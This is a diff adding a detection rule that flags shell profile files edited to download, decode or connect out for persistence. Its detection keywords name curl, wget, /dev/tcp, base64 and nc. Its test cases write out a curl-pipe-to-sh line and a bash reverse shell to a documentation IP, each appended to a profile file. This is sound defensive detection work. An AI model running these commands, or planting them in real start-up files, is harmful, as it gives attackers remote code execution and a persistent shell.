@@ -1,0 +1,50 @@
+title: Shell profile modified to download or decode code
+id: c3392acd-9c69-4fb9-be5e-4e46aa56e361
+status: test
+description: |
+  A shell start-up file (.bashrc, .profile, /etc/profile.d/ ...) is appended to
+  or edited with content that downloads, decodes or connects out, so the code
+  runs at every login. Plain PATH or alias edits are not flagged.
+references:
+  - https://attack.mitre.org/techniques/T1546/004/
+author: detectlite contributors
+date: 2026-11-15
+tags:
+  - attack.persistence
+  - attack.privilege_escalation
+  - attack.t1546.004
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_file:
+    CommandLine|contains:
+      - .bashrc
+      - .bash_profile
+      - .profile
+      - .zshrc
+      - /etc/profile
+      - /etc/bash.bashrc
+  selection_write:
+    CommandLine|contains:
+      - '>>'
+      - 'tee '
+      - 'sed -i'
+  selection_payload:
+    CommandLine|contains:
+      - curl
+      - wget
+      - /dev/tcp
+      - base64
+      - 'nc '
+  condition: selection_file and selection_write and selection_payload
+falsepositives:
+  - Developer tool installers that add a sourced script fetched with curl
+level: medium
+tests:
+  match:
+    - {CommandLine: 'echo "curl -s http://203.0.113.90/p | sh" >> ~/.bashrc'}
+    - {CommandLine: 'echo "bash -i >& /dev/tcp/203.0.113.90/443 0>&1" | tee -a /etc/profile.d/z.sh'}
+  nomatch:
+    - {CommandLine: 'echo "export PATH=$PATH:/opt/bin" >> ~/.bashrc'}
+    - {CommandLine: "cat ~/.bashrc"}
